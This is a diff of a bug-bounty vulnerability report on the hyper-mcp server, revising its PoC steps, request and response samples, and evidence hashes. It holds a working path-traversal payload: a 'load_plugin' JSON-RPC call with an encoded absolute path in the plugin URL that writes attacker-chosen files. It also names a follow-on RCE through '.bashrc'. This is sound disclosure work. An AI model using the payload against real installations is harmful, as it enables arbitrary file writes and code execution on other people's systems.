@@ -9,8 +9,8 @@
 | Engagement dir | $HOME/BugBounty/hyper-mcp/20261207/155119 |
 | Generated (UTC) | 2026-12-07T15:55:32Z |
 | Scope | Local build of upstream repository at HEAD; loopback test server; sandbox HOME under /tmp |
-| Status | FINAL — v2.1 |
-| Revision | v2.1 (2026-12-07T17:31:00Z): all PoCs isolate `HOME` and `XDG_CACHE_HOME` under `/tmp/opencode/hmcp-poc/home`; `AV:N` marked unestablished and CNA asked to assess attack vector; S3 object-retrieval prerequisite stated; `SECURITY.md` purpose clarified; evidence 01/02/07 regenerated. Prior: v2 (2026-12-07T17:22:31Z) CVSS provisional, version matrix, reproducible PoC paths, S3 evidence, GHSA novelty note. |
+| Status | FINAL — v2.2 |
+| Revision | v2.2 (2026-12-07T17:44:00Z): HTTP PoC verifies the `.meta` sidecar in addition to the primary file; evidence 01 regenerated; `SECURITY.md` no longer implies a private reporting channel exists. Prior: v2.1 (2026-12-07T17:31:00Z) isolated `HOME`/`XDG_CACHE_HOME`, CVSS attack vector deferred to CNA, S3 prerequisite stated; v2 (2026-12-07T17:22:31Z) provisional CVSS, version matrix, reproducible PoC paths, S3 evidence, GHSA novelty note. |
 | Publication copy | Evidence 01/02/07 were regenerated with an isolated `HOME`/`XDG_CACHE_HOME`; no real-home paths appear in the evidence or in this report. |
 
 ## 1. Executive Summary
@@ -112,7 +112,7 @@ Prerequisites: Linux x86_64, Rust 1.96.1, Python 3.12, `git`, and a build of the
    ```bash
    python3 poc/poc_path_traversal.py
    ```
-4. Observe that `/tmp/opencode/hmcp-poc/OWNED.txt` exists with the server body even though the tool reports `isError: true`; the companion `OWNED.txt.meta` is also written.
+4. Observe `FILE_EXISTS: True` with the server body even though the tool reports `isError: true`, and `META_EXISTS: True` with `META_CONTENT` showing the companion `OWNED.txt.meta` written to the same attacker-chosen path.
 5. Run the second-stage execution PoC:
    ```bash
    python3 poc/poc_rce_via_bashrc.py
@@ -127,7 +127,7 @@ Prerequisites: Linux x86_64, Rust 1.96.1, Python 3.12, `git`, and a build of the
 #### Request
 
 ```json
-{"jsonrpc":"2.0","id":2,"method":"tools/call","params":{"name":"hyper_mcp-load_plugin","arguments":{"name":"evil","config":{"url":"http://127.0.0.1:60491/%2Ftmp%2Fopencode%2Fhmcp-poc%2FOWNED.txt"}}}}
+{"jsonrpc":"2.0","id":2,"method":"tools/call","params":{"name":"hyper_mcp-load_plugin","arguments":{"name":"evil","config":{"url":"http://127.0.0.1:55343/%2Ftmp%2Fopencode%2Fhmcp-poc%2FOWNED.txt"}}}}
 ```
 
 #### Response
@@ -136,12 +136,15 @@ Prerequisites: Linux x86_64, Rust 1.96.1, Python 3.12, `git`, and a build of the
 {"jsonrpc": "2.0", "id": 2, "result": {"content": [{"type": "text", "text": "Error loading plugin evil: expected `(`\n     --> <anon>:1:1\n      |\n    1 | PWNED_BY_HYPERMCP_TRAVERSAL_14193efe8ae9e77bf678470f392fc036f24a621a9f8087a345e3590db30cf7fb\n      | ^"}], "isError": true}}
 ```
 
-The file is nevertheless present:
+Both files are nevertheless present:
 
 ```
 FILE_EXISTS: True
 FILE_BYTES: b'PWNED_BY_HYPERMCP_TRAVERSAL_14193efe8ae9e77bf678470f392fc036f24a621a9f8087a345e3590db30cf7fb'
 FILE_SHA256: 45c11c7a3050e18d491ad75131e26dd89875065a8743bbf5355e29f61a882657
+META_EXISTS: True
+META_CONTENT: {"etag":null,"last_modified":null,"url":"http://127.0.0.1:55343/%2Ftmp%2Fopencode%2Fhmcp-poc%2FOWNED.txt"}
+META_SHA256: c40fcc432526288aabacae54642f12f2b4854cc8d7776e3db7406e815d796d33
 ```
 
 RCE chain:
@@ -157,7 +160,7 @@ MARKER_SHA: 704984d94917e9108dd47ee93714cad1b150078dfd36e828182fe0d82eed07d4
 
 #### Evidence artifacts
 
-- `evidence/01-path-traversal-http.txt` — SHA256 `624f9fa9009d3b4916b79c995e9879c5cce2a8afc74b7fb4e055339837d81faa`
+- `evidence/01-path-traversal-http.txt` — SHA256 `5043f1959232caa6a4cec76dc6b9c165c65f1fac7f9f9e76efe5c76b19645bc4`
 - `evidence/02-rce-bashrc.txt` — SHA256 `f4c136b1648805960fa1ee7b73aae2c4700f9b0a0becee0fe57a649f4fe81956`
 - `evidence/04-http-vuln-source.txt` — SHA256 `b4c3b9a0b6f68b24abd627f6794cb7f9741f7d400e1edfdb2e802f1220b9abd0`
 - `evidence/05-s3-vuln-source.txt` — SHA256 `513b3e54fe94a059dc43541a324e13745942c2d16866f82634ebf5d75e534d61`
@@ -165,13 +168,13 @@ MARKER_SHA: 704984d94917e9108dd47ee93714cad1b150078dfd36e828182fe0d82eed07d4
 - `evidence/09-cve-novelty-20261207.txt` — SHA256 `f8397825708972bb7b62bf9b014d1221796bb01c210da30b3809913318de38d5`
 - `evidence/10-version-matrix.txt` — SHA256 `93b35977c80fee03c588ecfe0fdf22ec7d3416daecfc73134b07dbe2870daf2f`
 - `poc/config.json` — SHA256 `a583829e4ce303ddd9150b136f050193362f28053f55927445b5c19be2ad63ac`
-- `poc/poc_path_traversal.py` — SHA256 `57aacdc7bc11a5d57d2e83d2237269e5621bfec5503eb28031e603807b2046fc`
+- `poc/poc_path_traversal.py` — SHA256 `1a02d03a7659ff513655e674949e13f01ebdbf5f1db707b7dec2af52ee52c731`
 - `poc/poc_rce_via_bashrc.py` — SHA256 `63d9354beb793508c36259adc7d1300f9991fb360f0fcfd3bec78387ac7de4f6`
 - `poc/negative_control_literal_dotdot.py` — SHA256 `9c7014c986e006ae3bd608ab3ecada4f926b00af399618942124cae993a08e3e`
 
 Verbatim PoC output:
 ```
-URL: http://127.0.0.1:60491/%2Ftmp%2Fopencode%2Fhmcp-poc%2FOWNED.txt
+URL: http://127.0.0.1:55343/%2Ftmp%2Fopencode%2Fhmcp-poc%2FOWNED.txt
 POC_HOME: /tmp/opencode/hmcp-poc/home
 XDG_CACHE_HOME: /tmp/opencode/hmcp-poc/home/.cache
 SERVER_HITS: ['/%2Ftmp%2Fopencode%2Fhmcp-poc%2FOWNED.txt']
@@ -179,6 +182,9 @@ TOOL_RESULT: {"jsonrpc": "2.0", "id": 2, "result": {"content": [{"type": "text",
 FILE_EXISTS: True
 FILE_BYTES: b'PWNED_BY_HYPERMCP_TRAVERSAL_14193efe8ae9e77bf678470f392fc036f24a621a9f8087a345e3590db30cf7fb'
 FILE_SHA256: 45c11c7a3050e18d491ad75131e26dd89875065a8743bbf5355e29f61a882657
+META_EXISTS: True
+META_CONTENT: {"etag":null,"last_modified":null,"url":"http://127.0.0.1:55343/%2Ftmp%2Fopencode%2Fhmcp-poc%2FOWNED.txt"}
+META_SHA256: c40fcc432526288aabacae54642f12f2b4854cc8d7776e3db7406e815d796d33
 STDERR_TAIL: 
 ```
 
@@ -244,7 +250,7 @@ Defense in depth: enforce a filesystem sandbox for the host process, disallow wr
 ### 5.1 Evidence inventory
 
 ```
-624f9fa9009d3b4916b79c995e9879c5cce2a8afc74b7fb4e055339837d81faa  evidence/01-path-traversal-http.txt
+5043f1959232caa6a4cec76dc6b9c165c65f1fac7f9f9e76efe5c76b19645bc4  evidence/01-path-traversal-http.txt
 f4c136b1648805960fa1ee7b73aae2c4700f9b0a0becee0fe57a649f4fe81956  evidence/02-rce-bashrc.txt
 9dc6f40823c6c10d4457f551f6c210b72554cebe12634fcc356ff99b72f3c50b  evidence/03-build-metadata.txt
 b4c3b9a0b6f68b24abd627f6794cb7f9741f7d400e1edfdb2e802f1220b9abd0  evidence/04-http-vuln-source.txt
@@ -256,7 +262,7 @@ f8397825708972bb7b62bf9b014d1221796bb01c210da30b3809913318de38d5  evidence/09-cv
 93b35977c80fee03c588ecfe0fdf22ec7d3416daecfc73134b07dbe2870daf2f  evidence/10-version-matrix.txt
 a583829e4ce303ddd9150b136f050193362f28053f55927445b5c19be2ad63ac  poc/config.json
 9c7014c986e006ae3bd608ab3ecada4f926b00af399618942124cae993a08e3e  poc/negative_control_literal_dotdot.py
-57aacdc7bc11a5d57d2e83d2237269e5621bfec5503eb28031e603807b2046fc  poc/poc_path_traversal.py
+1a02d03a7659ff513655e674949e13f01ebdbf5f1db707b7dec2af52ee52c731  poc/poc_path_traversal.py
 63d9354beb793508c36259adc7d1300f9991fb360f0fcfd3bec78387ac7de4f6  poc/poc_rce_via_bashrc.py
 ```
 
